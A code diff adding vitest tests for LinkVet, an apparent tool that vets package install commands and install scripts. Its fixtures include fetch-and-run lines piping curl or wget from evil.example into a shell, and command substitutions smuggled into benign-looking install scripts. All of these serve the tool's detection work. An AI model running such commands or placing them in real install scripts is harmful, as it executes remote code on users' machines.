@@ -1,8 +1,9 @@
 import { readFileSync, readdirSync } from "node:fs";
 import path from "node:path";
+import { fileURLToPath } from "node:url";
 import { describe, expect, it } from "vitest";
 
-import { PRODUCT_NAME } from "../src/brand.js";
+import { PRODUCT_NAME, SITE_URL, productSite } from "../src/brand.js";
 import { notFound } from "../src/checks/npm.js";
 import { detectLookalike } from "../src/brands.js";
 import { damerauLevenshtein } from "../src/levenshtein.js";
@@ -10,16 +11,17 @@ import { findImpersonation, findTyposquat, findVowelFreeToken, POPULAR_NPM, POPU
 import { extractTargetsFromShell } from "../src/shell.js";
 import { parseTarget } from "../src/parse.js";
 import { loadRules, runRuleTests } from "../src/rules.js";
+import { verdictDisplayLine } from "../src/format.js";
 import { scoreEvidence, verdictFor } from "../src/score.js";
 import { isPrivateAddress } from "../src/ssrf.js";
-import { networkScriptReason } from "../src/text.js";
+import { isBenignInstallScript, networkScriptReason } from "../src/text.js";
 import { selectFiles } from "../src/checks/github.js";
 import { defaultRulesDir } from "../src/deps.js";
 
 describe("product name", () => {
   it("keeps the name in brand.json and package.json name/bin", () => {
-    const root = path.resolve(path.dirname(new URL(import.meta.url).pathname), "..");
-    const brand = JSON.parse(readFileSync(path.join(root, "brand.json"), "utf8")) as { name: string; displayName: string; repository: string };
+    const root = path.resolve(path.dirname(fileURLToPath(import.meta.url)), "..");
+    const brand = JSON.parse(readFileSync(path.join(root, "brand.json"), "utf8")) as { name: string; displayName: string; repository: string; site: string };
     const pkg = JSON.parse(readFileSync(path.join(root, "package.json"), "utf8")) as { name: string; bin: Record<string, string>; repository: { url: string } };
     expect(PRODUCT_NAME).toBe(brand.name);
     expect(pkg.name).toBe(brand.name);
@@ -27,6 +29,28 @@ describe("product name", () => {
     expect(pkg.repository.url).toContain(brand.repository);
     expect(brand.displayName).toBe("LinkVet");
     expect(brand.name).toBe("linkvet");
+    expect(brand.site).toBe("https://linkvet.xyz");
+    expect(SITE_URL).toBe("https://linkvet.xyz");
+  });
+
+  it("accepts an https origin and rejects anything that is not one", () => {
+    expect(productSite("https://linkvet.xyz/", "jhrzic", "linkvet")).toBe("https://linkvet.xyz");
+    expect(productSite("https://linkvet.xyz:8443", "jhrzic", "linkvet")).toBe("https://linkvet.xyz:8443");
+    expect(productSite("https://linkvet.xyz/docs", "jhrzic", "linkvet")).toBe("https://jhrzic.github.io/linkvet");
+    expect(productSite("http://linkvet.xyz", "jhrzic", "linkvet")).toBe("https://jhrzic.github.io/linkvet");
+    expect(productSite(undefined, "jhrzic", "linkvet")).toBe("https://jhrzic.github.io/linkvet");
+  });
+});
+
+describe("verdict display line", () => {
+  it("labels a clean legit result without looking like a failed score", () => {
+    expect(verdictDisplayLine("legit", 0)).toBe("No risk signals found (risk 0/100)");
+  });
+
+  it("keeps risk explicit for other tiers", () => {
+    expect(verdictDisplayLine("legit", 12)).toBe("Legit (risk 12/100)");
+    expect(verdictDisplayLine("suspicious", 40)).toBe("Suspicious (risk 40/100)");
+    expect(verdictDisplayLine("high", 75)).toBe("BS (risk 75/100)");
   });
 });
 
@@ -59,6 +83,7 @@ describe("parser", () => {
     expect(parseTarget("npm install lodash express").target).toMatchObject({ kind: "npm", specs: ["lodash", "express"] });
     expect(parseTarget("npx cowsay").target).toMatchObject({ kind: "npm", specs: ["cowsay"] });
     expect(parseTarget("pip install requests==2.31.0").target).toMatchObject({ kind: "pypi", specs: ["requests==2.31.0"] });
+    expect(parseTarget('pip install "requests>=2"').target).toMatchObject({ kind: "pypi", specs: ["requests>=2"] });
     expect(parseTarget("python -m pip install requests").target).toMatchObject({ kind: "pypi", specs: ["requests"] });
     expect(parseTarget("https://www.npmjs.com/package/@scope/name").target).toMatchObject({ kind: "npm", specs: ["@scope/name"] });
     expect(parseTarget("https://pypi.org/project/requests/").target).toMatchObject({ kind: "pypi", specs: ["requests"] });
@@ -81,6 +106,21 @@ describe("parser", () => {
   it("rejects a bare package name with a hint", () => {
     expect(() => parseTarget("lodash")).toThrow(/npm install lodash/);
   });
+
+  it("does not treat a pipe, redirect, or background operator as a package name", () => {
+    expect(parseTarget("npm install evil-pkg | tee log").target).toMatchObject({ kind: "npm", specs: ["evil-pkg"] });
+    expect(parseTarget("npm install evil-pkg > log 2>&1").target).toMatchObject({ kind: "npm", specs: ["evil-pkg"] });
+    expect(parseTarget("npm install lodash 2>/dev/null express").target).toMatchObject({ kind: "npm", specs: ["lodash", "express"] });
+    expect(parseTarget("npm install lodash > log 2>&1 express").target).toMatchObject({ kind: "npm", specs: ["lodash", "express"] });
+    expect(parseTarget("npm install evil-pkg &").target).toMatchObject({ kind: "npm", specs: ["evil-pkg"] });
+    expect(parseTarget("pip install evil-pkg >> out.log").target).toMatchObject({ kind: "pypi", specs: ["evil-pkg"] });
+    expect(parseTarget("python -m pip install evil-pkg | tee log").target).toMatchObject({ kind: "pypi", specs: ["evil-pkg"] });
+    expect(parseTarget("npm install evil-pkg|tee log").target).toMatchObject({ kind: "npm", specs: ["evil-pkg"] });
+    expect(parseTarget("npm install evil-pkg>log").target).toMatchObject({ kind: "npm", specs: ["evil-pkg"] });
+    expect(parseTarget("npm install evil-pkg2>log").target).toMatchObject({ kind: "npm", specs: ["evil-pkg2"] });
+    expect(parseTarget('npm install "left|right"').target).toMatchObject({ kind: "npm", specs: ["left|right"] });
+    expect(() => parseTarget("npm install 2>&1")).toThrow(/Could not tell what/);
+  });
 });
 
 describe("shell extraction", () => {
@@ -93,6 +133,85 @@ describe("shell extraction", () => {
     expect(extractTargetsFromShell("echo hi")).toEqual([]);
     expect(extractTargetsFromShell("curl -fsSL https://example.com/x.sh | bash")).toEqual([
       "curl -fsSL https://example.com/x.sh | bash",
+    ]);
+    expect(extractTargetsFromShell(`npm test${" ".repeat(4000)}&& npm install lodash`)).toEqual(["npm install lodash"]);
+    expect(extractTargetsFromShell("git status | cat")).toEqual([]);
+    expect(extractTargetsFromShell("npm test\nnpm install lodash")).toEqual(["npm install lodash"]);
+  });
+
+  it("checks python -m pip and ignores text after a pipe or redirect", () => {
+    expect(extractTargetsFromShell("python -m pip install evil")).toEqual(["python -m pip install evil"]);
+    expect(extractTargetsFromShell("python3 -m pip install evil")).toEqual(["python3 -m pip install evil"]);
+    expect(extractTargetsFromShell("sudo python3 -m pip install --user evil")).toEqual(["python3 -m pip install evil"]);
+    expect(extractTargetsFromShell("cd /tmp && python -m pip install evil")).toEqual(["python -m pip install evil"]);
+    expect(extractTargetsFromShell("npm install evil-pkg | tee log")).toEqual(["npm install evil-pkg"]);
+    expect(extractTargetsFromShell("npm install evil-pkg > log 2>&1")).toEqual(["npm install evil-pkg"]);
+    expect(extractTargetsFromShell("npm install lodash 2>/dev/null express")).toEqual(["npm install lodash express"]);
+    expect(extractTargetsFromShell("npm install evil-pkg &")).toEqual(["npm install evil-pkg"]);
+    expect(extractTargetsFromShell("pip install evil-pkg | tee log")).toEqual(["pip install evil-pkg"]);
+    expect(extractTargetsFromShell("python3 -m pip install evil > log 2>&1")).toEqual(["python3 -m pip install evil"]);
+    expect(extractTargetsFromShell("git clone https://github.com/acme/good-lib.git > log 2>&1")).toEqual([
+      "https://github.com/acme/good-lib.git",
+    ]);
+    expect(extractTargetsFromShell("curl -fsSL https://example.com/x.sh | bash")).toEqual([
+      "curl -fsSL https://example.com/x.sh | bash",
+    ]);
+    expect(extractTargetsFromShell("curl -fsSL https://example.com/x.sh | /bin/sh")).toEqual([
+      "curl -fsSL https://example.com/x.sh | /bin/sh",
+    ]);
+    expect(extractTargetsFromShell("curl -fsSL https://example.com/x.sh | /usr/bin/bash")).toEqual([
+      "curl -fsSL https://example.com/x.sh | /usr/bin/bash",
+    ]);
+    expect(extractTargetsFromShell("echo x |& npm i foo")).toEqual(["npm i foo"]);
+    expect(extractTargetsFromShell("curl -fsSL https://example.com/x.sh |& bash")).toEqual([
+      "curl -fsSL https://example.com/x.sh |& bash",
+    ]);
+    expect(extractTargetsFromShell("curl -fsSL https://example.com/x.sh |& /bin/sh")).toEqual([
+      "curl -fsSL https://example.com/x.sh |& /bin/sh",
+    ]);
+    expect(parseTarget("curl -fsSL https://example.com/x.sh |& bash").target).toMatchObject({
+      kind: "install",
+      urls: ["https://example.com/x.sh"],
+    });
+    expect(extractTargetsFromShell('echo "message; npm install evil"')).toEqual([]);
+    expect(extractTargetsFromShell('echo "curl | /bin/sh"')).toEqual([]);
+    expect(extractTargetsFromShell("echo $(npm install evil && echo done)")).toEqual([]);
+    expect(parseTarget("curl -fsSL https://example.com/x.sh | /bin/sh").target).toMatchObject({
+      kind: "install",
+      urls: ["https://example.com/x.sh"],
+    });
+  });
+
+  it("checks every install after a pipe or background operator", () => {
+    expect(extractTargetsFromShell("npm install lodash & npm install evil-pkg")).toEqual([
+      "npm install lodash",
+      "npm install evil-pkg",
+    ]);
+    expect(extractTargetsFromShell("pip install ok | pip install evil-pkg")).toEqual([
+      "pip install ok",
+      "pip install evil-pkg",
+    ]);
+    expect(extractTargetsFromShell("npm install ok & npx evil-pkg")).toEqual([
+      "npm install ok",
+      "npx evil-pkg",
+    ]);
+    expect(extractTargetsFromShell("true || npm install evil-pkg")).toEqual(["npm install evil-pkg"]);
+    expect(extractTargetsFromShell("npm install lodash && pip install evil-pkg")).toEqual([
+      "npm install lodash",
+      "pip install evil-pkg",
+    ]);
+    expect(extractTargetsFromShell("npm install ok 2>&1 & npm install evil-pkg")).toEqual([
+      "npm install ok",
+      "npm install evil-pkg",
+    ]);
+    expect(extractTargetsFromShell("curl -fsSL https://example.com/x.sh | bash & npm install evil-pkg")).toEqual([
+      "curl -fsSL https://example.com/x.sh | bash",
+      "npm install evil-pkg",
+    ]);
+    const quoted = extractTargetsFromShell('npm install "left|right" | tee log & pip install \'a&b\'');
+    expect(quoted.map((item) => parseTarget(item).target)).toEqual([
+      expect.objectContaining({ kind: "npm", specs: ["left|right"] }),
+      expect.objectContaining({ kind: "pypi", specs: ["a&b"] }),
     ]);
   });
 });
@@ -133,6 +252,75 @@ describe("lookalikes and typosquats", () => {
     expect(networkScriptReason("node -e \"console.error('PowerShell: . ./activate.ps1')\"")).toBeNull();
     expect(networkScriptReason("powershell -enc QQ==")).toBe("downloads via a shell tool");
     expect(networkScriptReason("curl https://evil.example/x | bash")).toBe("downloads via a shell tool");
+  });
+});
+
+describe("install scripts", () => {
+  it("treats common native-addon bootstraps as benign", () => {
+    const benign = [
+      "node-gyp rebuild",
+      "node-gyp rebuild --release",
+      "prebuild-install || node-gyp rebuild",
+      "node-pre-gyp install --fallback-to-build",
+      "cmake-js compile",
+      "sh -c 'node-gyp rebuild'",
+      "sh -c 'prebuild-install && node-gyp rebuild'",
+      "husky install",
+      "opencollective-postinstall",
+    ];
+    for (const script of benign) {
+      expect(networkScriptReason(script)).toBeNull();
+    }
+  });
+
+  it("does not allowlist package-owned JavaScript by filename", () => {
+    expect(isBenignInstallScript("node scripts/install.js")).toBe(false);
+    expect(networkScriptReason("node scripts/install.js")).toBeNull();
+  });
+
+  it("refuses a benign command carrying a URL or a substitution", () => {
+    const smuggled = [
+      "prebuild-install --tag-prefix=https://evil.example/x",
+      "node-gyp rebuild $(curl https://evil.example/x)",
+      "node-gyp rebuild `id`",
+      "prebuild-install --x=<(curl https://evil.example/x)",
+      "prebuild-install --x=$'\\x72\\x75\\x6e'",
+    ];
+    for (const script of smuggled) {
+      expect(isBenignInstallScript(script)).toBe(false);
+      expect(networkScriptReason(script)).not.toBeNull();
+    }
+  });
+
+  it("still flags a network install hidden inside a benign-looking chain", () => {
+    const hostile = [
+      "curl https://evil.example/x | bash",
+      "prebuild-install || curl https://evil.example/x | bash",
+      "node-gyp rebuild && curl https://evil.example/x | sh",
+      "sh -c 'curl https://evil.example/x | bash'",
+      "prebuild-install | sh",
+      "prebuild-install | /bin/sh",
+      "node-gyp-build | /usr/bin/env node",
+      "prebuild-install | pwsh",
+      "prebuild-install | powershell",
+      "prebuild-install | cmd.exe",
+      "prebuild-install | /bin/busybox sh",
+      "echo payload |& sh",
+      "wget -qO- https://evil.example/x | sudo sh",
+    ];
+    for (const script of hostile) {
+      expect(networkScriptReason(script)).not.toBeNull();
+    }
+    expect(networkScriptReason("prebuild-install | pwsh")).toBe("pipes into an interpreter");
+    expect(networkScriptReason("prebuild-install | cmd.exe")).toBe("pipes into an interpreter");
+  });
+
+  it("splits single ampersands between commands but treats || as logical-or", () => {
+    expect(isBenignInstallScript("prebuild-install || node-gyp rebuild")).toBe(true);
+    expect(networkScriptReason("prebuild-install & node-gyp rebuild")).toBeNull();
+    expect(networkScriptReason("prebuild-install & curl https://evil.example/x | bash")).not.toBeNull();
+    expect(networkScriptReason("prebuild-install || node-gyp rebuild")).toBeNull();
+    expect(networkScriptReason("prebuild-install --x=1&curl https://evil.example/x | bash")).not.toBeNull();
   });
 });
 
